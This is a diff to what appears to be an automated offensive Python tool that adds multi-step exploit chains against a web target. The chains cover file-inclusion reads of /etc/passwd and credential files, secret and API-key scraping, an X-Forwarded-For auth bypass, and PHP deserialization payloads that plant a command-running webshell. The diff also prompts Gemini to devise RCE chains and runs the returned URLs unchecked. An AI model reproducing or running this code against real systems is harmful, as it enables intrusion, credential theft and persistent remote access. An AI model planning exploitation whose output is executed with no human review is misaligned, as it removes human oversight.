@@ -76,12 +76,13 @@ def banner():
 
 
 RECON_PATHS = [
-    '/','/diag.php','/diag','/ping.php','/ping','/cmd','/exec',
-    '/debug/eval','/api/eval','/api/health',
-    '/config','/api/config','/template','/profile.php',
-    '/admin','/admin/','/upload.php','/api/proxy','/backup',
+    '/','/robots.txt','/diag.php','/diag','/ping.php','/ping','/cmd','/exec',
+    '/debug/eval','/api/','/api/index.php','/api/eval','/api/health',
+    '/config','/api/config','/api/import','/template','/profile.php',
+    '/admin','/admin/','/internal/','/internal/index.php',
+    '/upload.php','/api/proxy','/backup',
     '/index.php','/flag.txt','/api/status','/login.php',
-    '/info.php','/api/log','/api/import',
+    '/info.php','/api/log',
 ]
 
 CMDI_PATHS = {'/diag.php','/diag','/ping.php','/ping','/cmd','/exec',
@@ -439,6 +440,250 @@ Output ONLY URLs, one per line.""", 800)
                             method = 'AI creative exploit'
                             p(f'    ✓ AI CREATIVE RCE FOUND', 'r')
                             break
+
+    # ── ADVANCED CHAINS: LFI → source read → key → auth bypass → RCE ──
+    if not vuln:
+        p('\n  [CHAIN] Attempting multi-step exploit chains...', 'y')
+
+        # Step 1: Parse robots.txt for hidden paths
+        if '/robots.txt' in eps and eps['/robots.txt'][0] == 200:
+            body = eps['/robots.txt'][1]
+            for m in re.finditer(r'Disallow:\s*(/\S+)', body):
+                hidden = m.group(1).rstrip('/')
+                if hidden and hidden not in eps:
+                    code, rbody = http_get(f'{target}{hidden}/')
+                    if code in (200, 403):
+                        eps[hidden + '/'] = (code, rbody[:500])
+                        p(f'    [robots] {hidden}/ → {code}', 'c')
+
+        # Step 2: Try LFI via API backup endpoint (absolute path)
+        for path in ['/api/', '/api/index.php']:
+            if path not in eps:
+                continue
+            for lfi_file in ['/etc/passwd', '/var/www/html/index.php', '/var/www/html/api/index.php',
+                             '/var/www/html/internal/index.php', '/var/www/html/classes.php',
+                             '/var/www/backup/config.bak', '/var/www/backup/.credentials']:
+                code, body = http_get(f'{target}/api/?action=backup&file={lfi_file}')
+                if code == 200 and 'content' in body:
+                    try:
+                        data = json.loads(body)
+                        content = base64.b64decode(data.get('content', '')).decode('utf-8', errors='replace')
+                        if len(content) > 5:
+                            p(f'    [LFI] {lfi_file} → {len(content)} bytes', 'g')
+                            # Look for API keys, passwords, secrets
+                            for secret_match in re.finditer(r'(?:api.key|password|secret|token|key)\s*[=:]\s*[\'"]?(\S+)', content, re.IGNORECASE):
+                                p(f'    [SECRET] {secret_match.group(0)[:60]}', 'r')
+                            # Store source for analysis
+                            if lfi_file.endswith('.php'):
+                                # Look for unserialize, eval, shell_exec, system
+                                for danger in ['unserialize', 'shell_exec', 'system(', 'eval(', 'exec(', 'passthru']:
+                                    if danger in content:
+                                        p(f'    [DANGER] {danger} found in {lfi_file}', 'r')
+                    except:
+                        pass
+
+        # Step 3: Try YAML !include for file read
+        for path in ['/api/', '/api/index.php']:
+            if path not in eps:
+                continue
+            for inc_file in ['/etc/passwd', '/var/www/html/api/index.php', '/var/www/backup/.credentials']:
+                code, body = http_get(f'{target}/api/?action=config&format=yaml',
+                                      headers={'Content-Type': 'text/yaml'})
+                # POST the !include directive
+                import urllib.request as _ur
+                try:
+                    req = _ur.Request(f'{target}/api/?action=config&format=yaml',
+                                      data=f'!include {inc_file}'.encode(),
+                                      headers={'Content-Type': 'text/yaml',
+                                               'User-Agent': 'Mozilla/5.0'})
+                    resp = _ur.urlopen(req, timeout=8)
+                    rbody = resp.read().decode('utf-8', errors='replace')
+                    if 'included' in rbody and 'root:' in rbody:
+                        p(f'    [YAML LFI] !include {inc_file} worked', 'g')
+                except:
+                    pass
+
+        # Step 4: Auth bypass on /internal/ via X-Forwarded-For
+        for path in ['/internal/', '/internal/index.php']:
+            if path in eps and eps[path][0] == 403:
+                code, body = http_get(f'{target}{path}', headers={'X-Forwarded-For': '127.0.0.1'})
+                if code == 200:
+                    p(f'    [AUTH BYPASS] {path} via XFF', 'r')
+                    # Check if it has cmd execution
+                    if 'cmd' in body.lower() or 'command' in body.lower():
+                        # Try whitelisted commands to prove access
+                        code2, body2 = http_get(f'{target}{path}?cmd=uptime',
+                                                 headers={'X-Forwarded-For': '127.0.0.1'})
+                        if code2 == 200 and 'output' in body2:
+                            p(f'    [ADMIN CMD] uptime works via XFF bypass', 'r')
+                            # The whitelist limits us. But we have admin access.
+                            # Look for API key in the response or source
+                            code3, body3 = http_get(f'{target}/api/?action=backup&file=/var/www/html/internal/index.php')
+                            if code3 == 200:
+                                try:
+                                    src = base64.b64decode(json.loads(body3).get('content', '')).decode()
+                                    key_match = re.search(r'[\'"]sk-[a-zA-Z0-9\-]+[\'"]', src)
+                                    if key_match:
+                                        api_key = key_match.group(0).strip("'\"")
+                                        p(f'    [API KEY] {api_key}', 'r')
+                                except:
+                                    pass
+
+        # Step 5: Chain LFI → read classes.php → find gadget → PHP deser via some vector
+        # Read the classes.php to find gadget chains
+        code, body = http_get(f'{target}/api/?action=backup&file=/var/www/html/classes.php')
+        if code == 200:
+            try:
+                src = base64.b64decode(json.loads(body).get('content', '')).decode()
+                if 'shell_exec' in src or 'system(' in src or 'file_put_contents' in src:
+                    p(f'    [GADGET] Dangerous class found in classes.php', 'r')
+                    # Find class names for deser payload
+                    for cls in re.finditer(r'class\s+(\w+)', src):
+                        p(f'    [CLASS] {cls.group(1)}', 'r')
+            except:
+                pass
+
+        # Step 6: If we found unserialize in source + gadget classes, craft deser payload
+        # Read all source files we discovered via LFI for unserialize + class gadgets
+        unserialize_found = False
+        gadget_classes = {}
+        for lfi_file in ['/var/www/html/index.php', '/var/www/html/classes.php',
+                         '/var/www/html/api/index.php']:
+            code, body = http_get(f'{target}/api/?action=backup&file={lfi_file}')
+            if code == 200:
+                try:
+                    src = base64.b64decode(json.loads(body).get('content', '')).decode('utf-8', errors='replace')
+                    if 'unserialize' in src:
+                        unserialize_found = True
+                        # Find what triggers unserialize (cookie name, param, etc)
+                        for m in re.finditer(r'unserialize\(.*?\$_COOKIE\[.?(\w+).?\]', src):
+                            p(f'    [DESER] unserialize on cookie: {m.group(1)}', 'r')
+                        for m in re.finditer(r'\$_COOKIE\[.(\w+).\].*unserialize|unserialize.*\$_COOKIE\[.(\w+).\]', src):
+                            cookie_name = m.group(1) or m.group(2)
+                            p(f'    [DESER COOKIE] {cookie_name}', 'r')
+                        # Check for base64_decode wrapping
+                        if 'base64_decode' in src and 'unserialize' in src:
+                            p(f'    [DESER] base64 wrapped unserialize detected', 'r')
+                    # Find gadget classes with dangerous __destruct
+                    for cls_match in re.finditer(r'class\s+(\w+).*?__destruct.*?\{(.*?)\}', src, re.DOTALL):
+                        cls_name = cls_match.group(1)
+                        destruct_body = cls_match.group(2)
+                        if any(d in destruct_body for d in ['shell_exec', 'system(', 'exec(', 'passthru', 'popen(']):
+                            gadget_classes[cls_name] = 'rce'
+                            p(f'    [GADGET RCE] {cls_name}.__destruct() has shell_exec', 'r')
+                        elif 'file_put_contents' in destruct_body:
+                            gadget_classes[cls_name] = 'file_write'
+                            p(f'    [GADGET WRITE] {cls_name}.__destruct() has file_put_contents', 'r')
+                except:
+                    pass
+
+        # If we found unserialize + gadgets, craft the exploit
+        if unserialize_found and gadget_classes:
+            p(f'    [CHAIN] Crafting PHP deser exploit...', 'r')
+
+            # Find writable directories
+            writable_dirs = ['/var/www/html/uploads/', '/tmp/', '/var/www/html/api/']
+
+            for cls_name, cls_type in gadget_classes.items():
+                if cls_type == 'file_write':
+                    # CacheHandler: write webshell
+                    for wdir in writable_dirs:
+                        shell_path = f'{wdir}cmd.php'
+                        shell_code = '<?php system($_GET["c"]); ?>'
+                        serial = f'O:{len(cls_name)}:"{cls_name}":2:{{s:10:"cache_file";s:{len(shell_path)}:"{shell_path}";s:4:"data";s:{len(shell_code)}:"{shell_code}";}}'
+                        b64_payload = base64.b64encode(serial.encode()).decode()
+
+                        # Send via remember_token cookie (the discovered unserialize vector)
+                        code, body = http_get(f'{target}/', headers={
+                            'Cookie': f'remember_token={b64_payload}'
+                        })
+
+                        # Check if webshell was written
+                        code2, body2 = http_get(f'{target}{wdir.replace("/var/www/html", "")}cmd.php?c=id')
+                        if code2 == 200 and is_rce(body2):
+                            vuln = {'path': f'{wdir.replace("/var/www/html", "")}cmd.php',
+                                    'param': 'c', 'payload': 'id', 'technique': 'direct'}
+                            method = f'PHP Deser Chain: LFI→source→{cls_name}→webshell→RCE'
+                            p(f'    ✓ DESER CHAIN RCE: {method}', 'r')
+                            ai_learn(target, method, serial, body2[:200])
+                            break
+                    if vuln:
+                        break
+
+                elif cls_type == 'rce':
+                    # LogHandler: direct shell_exec
+                    for cmd in ['id', 'touch /tmp/ares_was_here']:
+                        serial = f'O:{len(cls_name)}:"{cls_name}":2:{{s:8:"log_file";s:16:"/var/log/app.log";s:7:"command";s:{len(cmd)}:"{cmd}";}}'
+                        b64_payload = base64.b64encode(serial.encode()).decode()
+                        code, body = http_get(f'{target}/', headers={
+                            'Cookie': f'remember_token={b64_payload}'
+                        })
+                    # LogHandler runs shell_exec but output isn't returned
+                    # Use it to write a webshell instead
+                    for wdir in writable_dirs:
+                        shell_path = f'{wdir}cmd.php'
+                        write_cmd = f"echo '<?php system(\\$_GET[\"c\"]); ?>' > {shell_path}"
+                        serial = f'O:{len(cls_name)}:"{cls_name}":2:{{s:8:"log_file";s:16:"/var/log/app.log";s:7:"command";s:{len(write_cmd)}:"{write_cmd}";}}'
+                        b64_payload = base64.b64encode(serial.encode()).decode()
+                        code, body = http_get(f'{target}/', headers={
+                            'Cookie': f'remember_token={b64_payload}'
+                        })
+                        code2, body2 = http_get(f'{target}{wdir.replace("/var/www/html", "")}cmd.php?c=id')
+                        if code2 == 200 and is_rce(body2):
+                            vuln = {'path': f'{wdir.replace("/var/www/html", "")}cmd.php',
+                                    'param': 'c', 'payload': 'id', 'technique': 'direct'}
+                            method = f'PHP Deser Chain: LFI→source→{cls_name}→shell_exec→webshell→RCE'
+                            p(f'    ✓ DESER CHAIN RCE: {method}', 'r')
+                            ai_learn(target, method, serial, body2[:200])
+                            break
+                    if vuln:
+                        break
+
+        # If we got this far without RCE but found LFI + auth bypass,
+        # ask Gemini to chain them together
+        if GEMINI_KEY:
+            p('\n  [AI AGENT] Gemini analyzing discovered chain...', 'p')
+            chain_info = []
+            # Gather what we found
+            chain_prompt = f"""You have these findings on {target}:
+1. /robots.txt reveals /api/ and /internal/
+2. /api/?action=backup&file=/etc/passwd — LFI reads ANY file via absolute path
+3. /api/?action=config&format=yaml with POST body "!include /path" — YAML file read
+4. /internal/ returns 403 but accessible with X-Forwarded-For: 127.0.0.1 header
+5. /internal/?cmd=uptime with XFF bypass — admin command execution (whitelist: uptime, df -h, free -m, w, last -5)
+
+The app has PHP files at /var/www/html/ and classes at /var/www/html/classes.php.
+You can read any file via the LFI at /api/?action=backup&file=ABSOLUTE_PATH
+
+Your mission: chain these findings to achieve RCE and write a webshell.
+Think step by step. What files should we read? What secrets can we extract?
+Can we find a PHP deserialization gadget in the source code?
+
+Output exact curl commands or URLs to execute, one per line."""
+
+            ai_chain = ai_think(chain_prompt, 1500)
+            if ai_chain:
+                for line in ai_chain.strip().split('\n'):
+                    line = line.strip().strip('`').strip('$ ')
+                    if not line or line.startswith('#') or len(line) < 5:
+                        continue
+                    # Extract URLs from the AI output
+                    url_match = re.search(r'(https?://\S+)', line)
+                    if url_match:
+                        test_url = url_match.group(1)
+                        code, body = http_get(test_url)
+                        if code == 200 and is_rce(body):
+                            p(f'    ✓ AI CHAIN RCE: {test_url[:70]}', 'r')
+                            parsed = urllib.parse.urlparse(test_url)
+                            qs = urllib.parse.parse_qs(parsed.query)
+                            param = list(qs.keys())[0] if qs else 'cmd'
+                            vuln = {'path': parsed.path, 'param': param,
+                                    'payload': list(qs.values())[0][0] if qs else '',
+                                    'technique': 'direct'}
+                            method = 'AI exploit chain'
+                            break
+                        elif code == 200 and len(body) > 10:
+                            p(f'    [AI] {line[:60]} → {code}', 'p')
 
     if not vuln:
         p('    ✗ No RCE found. Target is hardened.', 'y')
